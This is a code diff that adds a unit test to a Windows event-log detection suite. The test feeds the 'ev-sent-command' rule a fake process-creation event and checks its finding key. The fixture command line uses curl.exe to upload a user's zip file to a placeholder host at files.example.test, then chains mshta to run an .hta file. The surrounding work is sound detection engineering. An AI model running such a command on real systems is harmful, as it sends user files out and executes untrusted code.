@@ -159,6 +159,18 @@ class EvtxRuleTests(unittest.TestCase):
         self.assertTrue(any("netsh i p a v" in c for c in cmds))
         self.assertFalse(any("guide.hta" in c or "desk.cpl" in c or "Documents" in c or "style.xsl" in c or "show all" in c for c in cmds))
 
+    def test_ev_sent_command_keeps_key_when_more_proxies_also_matches(self):
+        from backend.listings import _finding_key
+        cmd = "curl.exe -T C:\\Users\\sam\\a.zip https://files.example.test/up & mshta C:\\Users\\a\\x.hta"
+        events = [{
+            "id": 4688, "t": self.T, "provider": "Microsoft-Windows-Security-Auditing",
+            "data": {"SubjectUserName": "sam", "SubjectDomainName": "EXAMPLE", "NewProcessName": "C:\\Windows\\System32\\cmd.exe", "CommandLine": cmd, "ParentProcessName": "C:\\Windows\\System32\\cmd.exe"},
+        }]
+        got = run_evtx_worker("Security.evtx", "Security", events)
+        rules = [f["rule"] for f in got]
+        self.assertEqual(rules, ["ev-sent-command"], got)
+        self.assertEqual(got[0]["key"], _finding_key("ev-sent-command", cmd[:160]))
+
     def test_odd_parent_shell_rule_and_lookalikes(self):
         sys1 = lambda dt, img, cmd, par, pcmd="": {"id": 1, "t": self.T + dt, "provider": "Microsoft-Windows-Sysmon",
             "data": {"User": "EXAMPLE\\sam", "Image": img, "CommandLine": cmd, "ParentImage": par, "ParentCommandLine": pcmd or par}}
